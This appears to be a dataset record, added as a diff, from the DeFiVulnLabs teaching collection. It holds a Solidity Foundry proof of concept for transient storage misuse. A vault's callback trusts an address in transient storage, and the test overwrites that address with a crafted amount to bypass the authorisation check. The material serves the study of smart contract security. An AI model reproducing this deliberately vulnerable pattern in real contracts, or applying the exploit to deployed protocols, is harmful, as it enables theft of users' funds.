@@ -1,0 +1,21 @@
+{
+  "id": "defivuln_transient_storage_mis",
+  "slug": "transientstorag_transientstorag",
+  "vuln_type": "Transient Storage Misuse",
+  "protocol_name": "Transient Storage Misuse",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Smart contract vulnerability example: Transient Storage Misuse",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.24;\n\nimport \"forge-std/Test.sol\";\n\n/*\nSIR (Storage Injection via Reentrancy) vulnerability transient storage test\nReference: https://www.coveragelabs.io/blog/post/sir-exploit\nSolidity 0.8.24+ transient storage\n*/\n\n// Simplified transient storage vulnerability demonstration\n\ncontract SimpleVault {\n    // mint function\n    function mint(uint256 amountToDeposit) external returns (uint256) {\n        // Write vault address (address(this)) to transient storage\n        address vault = address(this);\n        assembly {\n            tstore(1, vault)\n        }\n        \n        // Directly call own callback function\n        this.SwapCallback(amountToDeposit, \"\");\n        \n    }\n    \n    // Simulate SwapCallback callback function\n    function SwapCallback(uint256 amount ,bytes calldata data) external {\n        // Read vault address from transient storage\n        address vault;\n        assembly {\n            vault := tload(1)\n        }\n\n        // Check if caller is a legitimate vault\n        require(msg.sender == vault, \"Not authorized\");\n        \n        if (vault == address(this)) {\n            // Output vault address for observation\n            console.log(\"vault address:\", vault);\n            // Write the returned amount to transient storage\n            assembly {\n                tstore(1, amount)\n            }\n        } else {\n            console.log(\"Manipulated vault address:\", vault);\n        }\n    }\n\n}\n\ncontract TransientStorageMisuseTest is Test {\n    SimpleVault vault;\n    \n    function setUp() public {\n        vault = new SimpleVault();\n    }\n\n\n    function testStorageExploit() public {\n        // First, let's check what address we want to get\n        console.log(\"Target address:\", address(this));\n        \n        // Convert the address to uint256\n        uint256 amount = uint256(uint160(address(this)));\n        emit log_named_uint(\"Amount needed\", amount);\n        \n        // Now use this amount in the mint function\n        vault.mint(amount);\n        // Exploit callback\n        vault.SwapCallback(0, \"\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/TransientStorageMisuse.t.sol"
+  }
+}
